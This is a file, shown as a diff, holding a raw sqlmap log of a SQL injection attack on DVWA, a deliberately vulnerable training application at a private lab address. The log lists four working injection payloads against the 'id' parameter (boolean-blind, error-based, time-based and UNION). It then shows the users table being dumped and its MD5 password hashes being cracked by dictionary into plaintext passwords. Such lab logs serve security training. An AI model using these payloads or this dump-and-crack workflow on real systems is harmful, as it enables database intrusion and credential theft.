@@ -1,0 +1,131 @@
+Cookie: security=low; PHPSESSID=9f3e7486f94798340f048939a16c7c08
+        ___
+       __H__
+ ___ ___[.]_____ ___ ___  {1.10.12#stable}
+|_ -| . [.]     | .'| . |
+|___|_  ["]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 16:26:19 /2026-12-19/
+
+[16:26:19] [WARNING] using '/root/sqlmap-out' as the output directory
+[16:26:19] [INFO] testing connection to the target URL
+[16:26:19] [INFO] checking if the target is protected by some kind of WAF/IPS
+[16:26:19] [INFO] testing if the target URL content is stable
+[16:26:20] [INFO] target URL content is stable
+[16:26:20] [INFO] testing if GET parameter 'id' is dynamic
+[16:26:20] [WARNING] GET parameter 'id' does not appear to be dynamic
+[16:26:20] [INFO] heuristic (basic) test shows that GET parameter 'id' might be SQL injectable (possible DBMS: 'MySQL')
+[16:26:20] [INFO] heuristic (XSS) test shows that GET parameter 'id' might be vulnerable to cross-site scripting (XSS) attacks
+[16:26:20] [INFO] testing for SQL injection on GET parameter 'id'
+it looks like the back-end DBMS is 'MySQL'. Do you want to skip test payloads specific for other DBMSes? [Y/n] Y
+for the remaining tests, do you want to include all tests for 'MySQL' extending provided level (1) and risk (1) values? [Y/n] Y
+[16:26:20] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[16:26:20] [WARNING] reflective value(s) found and filtering out
+[16:26:20] [INFO] testing 'Boolean-based blind - Parameter replace (original value)'
+[16:26:20] [INFO] testing 'Generic inline queries'
+[16:26:20] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause (MySQL comment)'
+[16:26:21] [INFO] testing 'OR boolean-based blind - WHERE or HAVING clause (MySQL comment)'
+[16:26:22] [INFO] testing 'OR boolean-based blind - WHERE or HAVING clause (NOT - MySQL comment)'
+[16:26:22] [INFO] GET parameter 'id' appears to be 'OR boolean-based blind - WHERE or HAVING clause (NOT - MySQL comment)' injectable (with --not-string="Me")
+[16:26:22] [INFO] testing 'MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)'
+[16:26:22] [INFO] testing 'MySQL >= 5.6 OR error-based - WHERE or HAVING clause (GTID_SUBSET)'
+[16:26:22] [INFO] testing 'MySQL >= 8.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UUID_TO_BIN)'
+[16:26:22] [INFO] testing 'MySQL >= 8.0 OR error-based - WHERE or HAVING clause (UUID_TO_BIN)'
+[16:26:22] [INFO] testing 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)'
+[16:26:22] [INFO] testing 'MySQL >= 5.1 OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)'
+[16:26:22] [INFO] testing 'MySQL >= 5.5 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (BIGINT UNSIGNED)'
+[16:26:22] [INFO] testing 'MySQL >= 5.5 OR error-based - WHERE or HAVING clause (BIGINT UNSIGNED)'
+[16:26:22] [INFO] testing 'MySQL >= 5.5 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXP)'
+[16:26:22] [INFO] testing 'MySQL >= 5.5 OR error-based - WHERE or HAVING clause (EXP)'
+[16:26:22] [INFO] testing 'MySQL >= 5.7.8 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (JSON_KEYS)'
+[16:26:22] [INFO] testing 'MySQL >= 5.7.8 OR error-based - WHERE or HAVING clause (JSON_KEYS)'
+[16:26:22] [INFO] testing 'MySQL >= 5.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)'
+[16:26:22] [INFO] testing 'MySQL >= 5.0 OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)'
+[16:26:22] [INFO] testing 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UPDATEXML)'
+[16:26:22] [INFO] testing 'MySQL >= 5.1 OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UPDATEXML)'
+[16:26:22] [INFO] testing 'MySQL >= 4.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)'
+[16:26:22] [INFO] GET parameter 'id' is 'MySQL >= 4.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)' injectable 
+[16:26:22] [INFO] testing 'MySQL inline queries'
+[16:26:22] [INFO] testing 'MySQL >= 5.0.12 stacked queries (comment)'
+[16:26:22] [INFO] testing 'MySQL >= 5.0.12 stacked queries'
+[16:26:22] [INFO] testing 'MySQL >= 5.0.12 stacked queries (query SLEEP - comment)'
+[16:26:22] [INFO] testing 'MySQL >= 5.0.12 stacked queries (query SLEEP)'
+[16:26:22] [INFO] testing 'MySQL < 5.0.12 stacked queries (BENCHMARK - comment)'
+[16:26:22] [INFO] testing 'MySQL < 5.0.12 stacked queries (BENCHMARK)'
+[16:26:22] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)'
+[16:26:32] [INFO] GET parameter 'id' appears to be 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)' injectable 
+[16:26:32] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'
+[16:26:32] [INFO] testing 'MySQL UNION query (NULL) - 1 to 20 columns'
+[16:26:32] [INFO] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found
+[16:26:32] [INFO] 'ORDER BY' technique appears to be usable. This should reduce the time needed to find the right number of query columns. Automatically extending the range for current UNION query injection technique test
+[16:26:32] [INFO] target URL appears to have 2 columns in query
+[16:26:32] [INFO] GET parameter 'id' is 'MySQL UNION query (NULL) - 1 to 20 columns' injectable
+[16:26:32] [WARNING] in OR boolean-based injection cases, please consider usage of switch '--drop-set-cookie' if you experience any problems during data retrieval
+GET parameter 'id' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+sqlmap identified the following injection point(s) with a total of 194 HTTP(s) requests:
+---
+Parameter: id (GET)
+    Type: boolean-based blind
+    Title: OR boolean-based blind - WHERE or HAVING clause (NOT - MySQL comment)
+    Payload: id=1' OR NOT 4364=4364#&Submit=Submit
+
+    Type: error-based
+    Title: MySQL >= 4.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)
+    Payload: id=1' AND ROW(3890,6489)>(SELECT COUNT(*),CONCAT(0x71786a7871,(SELECT (ELT(3890=3890,1))),0x7178707a71,FLOOR(RAND(0)*2))x FROM (SELECT 6409 UNION SELECT 3512 UNION SELECT 5616 UNION SELECT 2138)a GROUP BY x)-- vnEQ&Submit=Submit
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: id=1' AND (SELECT 6111 FROM (SELECT(!SLEEP(5)))ITUI)-- RILx&Submit=Submit
+
+    Type: UNION query
+    Title: MySQL UNION query (NULL) - 2 columns
+    Payload: id=1' UNION ALL SELECT CONCAT(0x71786a7871,0x6a736361717a5a4b68496a477766747577544477674a74435749575a6b4d494e6249414750535073,0x7178707a71),NULL#&Submit=Submit
+---
+[16:26:32] [INFO] the back-end DBMS is MySQL
+web server operating system: Linux Ubuntu 8.04 (Hardy Heron)
+web application technology: Apache 2.2.8, PHP 5.2.4
+back-end DBMS: MySQL >= 4.1
+[16:26:33] [INFO] fetching columns for table 'users' in database 'dvwa'
+[16:26:33] [INFO] fetching entries for table 'users' in database 'dvwa'
+[16:26:33] [INFO] recognized possible password hashes in column 'password'
+do you want to store hashes to a temporary file for eventual further processing with other tools [y/N] N
+do you want to crack them via a dictionary-based attack? [Y/n/q] Y
+[16:26:33] [INFO] using hash method 'md5_generic_passwd'
+what dictionary do you want to use?
+[1] default dictionary file '/usr/share/sqlmap/data/txt/wordlist.tx_' (press Enter)
+[2] custom dictionary file
+[3] file with list of dictionary files
+> 1
+[16:26:33] [INFO] using default dictionary
+do you want to use common password suffixes? (slow!) [y/N] N
+[16:26:33] [INFO] starting dictionary-based cracking (md5_generic_passwd)
+[16:26:33] [INFO] starting 12 processes 
+
+[16:26:34] [INFO] cracked password 'abc123' for hash 'e99a18c428cb38d5f260853678922e03'
+
+[16:26:34] [INFO] cracked password 'charley' for hash '8d3533d75ae2c3966d7e0d4fcc69216b'
+
+[16:26:35] [INFO] cracked password 'letmein' for hash '0d107d09f5bbe40cade3de5c71e9e9b7'
+
+[16:26:35] [INFO] cracked password 'password' for hash '5f4dcc3b5aa765d61d8327deb882cf99'
+
+Table: users
+[5 entries]
++---------+---------+-------------------------------------------------------+---------------------------------------------+-----------+------------+
+| user_id | user    | avatar                                                | password                                    | last_name | first_name |
++---------+---------+-------------------------------------------------------+---------------------------------------------+-----------+------------+
+| 1       | admin   | http://172.16.123.129/dvwa/hackable/users/admin.jpg   | 5f4dcc3b5aa765d61d8327deb882cf99 (password) | admin     | admin      |
+| 2       | gordonb | http://172.16.123.129/dvwa/hackable/users/gordonb.jpg | e99a18c428cb38d5f260853678922e03 (abc123)   | Brown     | Gordon     |
+| 3       | 1337    | http://172.16.123.129/dvwa/hackable/users/1337.jpg    | 8d3533d75ae2c3966d7e0d4fcc69216b (charley)  | Me        | Hack       |
+| 4       | pablo   | http://172.16.123.129/dvwa/hackable/users/pablo.jpg   | 0d107d09f5bbe40cade3de5c71e9e9b7 (letmein)  | Picasso   | Pablo      |
+| 5       | smithy  | http://172.16.123.129/dvwa/hackable/users/smithy.jpg  | 5f4dcc3b5aa765d61d8327deb882cf99 (password) | Smith     | Bob        |
++---------+---------+-------------------------------------------------------+---------------------------------------------+-----------+------------+
+
+[16:26:36] [INFO] table 'dvwa.users' dumped to CSV file '/root/sqlmap-out/alvo/dump/dvwa/users.csv'
+[16:26:36] [INFO] fetched data logged to text files under '/root/sqlmap-out/alvo'
+
+[*] ending @ 16:26:36 /2026-12-19/
+
